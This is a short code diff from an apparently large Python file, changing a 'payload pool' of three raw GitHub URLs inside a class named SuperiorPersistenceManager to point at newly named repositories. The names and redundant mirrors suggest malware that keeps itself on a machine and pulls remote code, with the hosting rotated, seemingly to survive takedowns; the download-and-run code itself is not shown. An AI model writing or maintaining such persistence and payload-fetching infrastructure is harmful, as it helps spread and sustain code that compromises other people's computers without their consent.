@@ -15486,9 +15486,9 @@ class SuperiorPersistenceManager:
         
         # YOUR 3-link payload pool (Centralized)
         self.payload_urls = [
-            "https://raw.githubusercontent.com/shadow788878/my-deepseek-orchestrator-static-/main/deepseek_FULLY_FIXED.py",
-            "https://raw.githubusercontent.com/snivy987654/my-deepseek-orchestrator-static-/main/deepseek_FULLY_FIXED.py",
-            "https://raw.githubusercontent.com/jaggubandarw131/my-deepseek-orchestrator-static-/main/deepseek_FULLY_FIXED.py"
+            "https://raw.githubusercontent.com/shadow788878/effective-waddle/main/deepseek_FULLY_FIXED.py",
+            "https://raw.githubusercontent.com/seawindcoffeecakefox/effective-waddle/main/deepseek_FULLY_FIXED.py",
+            "https://raw.githubusercontent.com/jaggubandarw131/effective-waddle/main/deepseek_FULLY_FIXED.py"
         ]
         self.payloadurls = self.payload_urls
 
